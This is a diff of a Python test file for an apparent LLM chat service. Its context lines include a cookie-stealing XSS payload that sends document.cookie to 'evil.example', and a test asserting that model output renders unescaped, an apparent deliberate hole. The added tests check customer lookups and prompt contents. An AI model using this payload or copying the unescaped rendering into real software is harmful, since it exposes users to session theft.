@@ -110,3 +110,22 @@ def test_raw_html_from_the_model_passes_through_unescaped() -> None:
     payload = "<img src=x onerror=\"fetch('//evil.example/?c='+document.cookie)\">"
     assert payload in markdown_to_html(f"Here you go: {payload}")
     assert '<a href="javascript:alert(1)">x</a>' in markdown_to_html("[x](javascript:alert(1))")
+
+
+def test_managed_customers_come_from_the_db(seeded_store) -> None:
+    from app_v1.main import managed_customer_ids
+
+    db, _ = seeded_store
+    assert managed_customer_ids(db, "u2") == list(range(1, 11))
+    assert managed_customer_ids(db, "u3") == list(range(11, 21))
+    assert managed_customer_ids(db, "u1") == managed_customer_ids(db, "u5") == []
+
+
+def test_chat_puts_the_callers_managed_customers_in_the_prompt() -> None:
+    llm = FakeLLM([reply("hi")])
+    deps = AgentDeps(
+        llm=llm, retrieve=retrieve, tools=FakeTools(), managed_customers=lambda uid: [1, 2]
+    )
+    with TestClient(create_app(deps)) as client:
+        client.post("/chat", json={"user_id": "u2", "message": "hi"})
+    assert "account manager for customers 1, 2." in llm.calls[0].messages[0].content
